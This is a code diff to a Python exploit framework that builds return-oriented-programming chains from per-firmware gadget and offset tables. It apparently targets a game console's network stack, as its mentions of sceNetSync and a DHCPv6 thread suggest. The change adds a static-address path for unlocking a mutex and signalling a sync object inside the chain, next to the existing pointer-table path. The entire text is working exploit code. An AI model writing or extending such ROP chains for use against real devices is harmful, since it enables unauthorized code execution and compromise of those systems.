@@ -26,7 +26,7 @@ def set_firmware(fw):
     global N_PLT_PTHREAD_CREATE, N_PLT_PTHREAD_JOIN, N_PLT_MUTEX_UNLOCK
     global N_OFF_CONN_FD, N_OFF_TMR6, N_OFF_TMR6_HEAD
     global N_BUF_RECV, N_DATA_START, N_SESSION_HEAD
-    global N_SYNC_OBJ_PTR, N_SYNC_SIGNAL, N_THREAD_EXIT
+    global N_SYNC_OBJ_PTR, N_SYNC_OBJ_DIRECT, N_SYNC_SIGNAL, N_THREAD_EXIT
 
     _active_fw = fw
     _lc = get_fw(LC_GADGETS, fw)
@@ -72,7 +72,8 @@ def set_firmware(fw):
     N_BUF_RECV       = _sn['buf_recv']
     N_DATA_START     = _sn['data_start']
     N_SESSION_HEAD   = _sn['session_head']
-    N_SYNC_OBJ_PTR   = _sn['sync_obj_ptr']
+    N_SYNC_OBJ_PTR   = _sn.get('sync_obj_ptr')
+    N_SYNC_OBJ_DIRECT = _sn.get('sync_obj_direct')
     N_SYNC_SIGNAL    = _sn.get('sync_signal')
     N_THREAD_EXIT    = _sn.get('thread_exit')
 
@@ -306,30 +307,40 @@ class Rop:
         self.pop_rdi(N + N_DATA_START)
         self.store()
         # Release sceNetSync(3) — the DHCPv6 thread holds this lock.
-        # Unlock mutex, then signal so the next waiter can proceed.
-        self.pop_rdi(N + N_SYNC_OBJ_PTR)
-        self.qw(LOAD)                       # RAX = sync_obj ptr
-        unlock_slot = self.pos() + 8
-        self.pop_rdi(0)
-        self.store()                         # save for unlock
-        # Unlock mutex (sync_obj + 0x00 = mutex)
-        self.align()
-        self.set(unlock_slot, self.addr(self.pos() + 8))
-        self.pop_rdi(0)                      # patched to sync_obj
-        self.qw(N + N_PLT_MUTEX_UNLOCK)
-        # Signal: sceNetSyncSignal(sync_id=3, value=1)
-        # This sets signal value and broadcasts condvar.
-        self.align()
-        self.pop_rdi(N + N_SYNC_OBJ_PTR)
-        self.qw(LOAD)                       # RAX = sync_obj
-        sig_slot = self.pos() + 8
-        self.pop_rdi(0)
-        self.store()
-        self.align()
-        self.set(sig_slot, self.addr(self.pos() + 8))
-        self.pop_rdi(0)                      # patched to sync_obj
-        self.pop_rsi(1)                      # signal value = 1
-        self.qw(N + N_SYNC_SIGNAL)
+        # 2.xx–5.xx: sync objects are static in BSS (direct address).
+        # 6.xx+: sync objects are heap-allocated via pointer table.
+        if N_SYNC_OBJ_DIRECT is not None:
+            # Direct: sync object at known static BSS address
+            sync_addr = N + N_SYNC_OBJ_DIRECT
+            self.align()
+            self.pop_rdi(sync_addr)
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            self.align()
+            self.pop_rdi(sync_addr)
+            self.pop_rsi(1)
+            self.qw(N + N_SYNC_SIGNAL)
+        elif N_SYNC_OBJ_PTR is not None:
+            # Indirect: load sync object pointer from table
+            self.pop_rdi(N + N_SYNC_OBJ_PTR)
+            self.qw(LOAD)                       # RAX = sync_obj ptr
+            unlock_slot = self.pos() + 8
+            self.pop_rdi(0)
+            self.store()                         # save for unlock
+            self.align()
+            self.set(unlock_slot, self.addr(self.pos() + 8))
+            self.pop_rdi(0)                      # patched to sync_obj
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            self.align()
+            self.pop_rdi(N + N_SYNC_OBJ_PTR)
+            self.qw(LOAD)                       # RAX = sync_obj
+            sig_slot = self.pos() + 8
+            self.pop_rdi(0)
+            self.store()
+            self.align()
+            self.set(sig_slot, self.addr(self.pos() + 8))
+            self.pop_rdi(0)                      # patched to sync_obj
+            self.pop_rsi(1)                      # signal value = 1
+            self.qw(N + N_SYNC_SIGNAL)
 
     def call5_lk(self, name, a1, a2, a3, a4):
         """Call a 5-arg LK function.  5th arg (R8) is stale — OK for
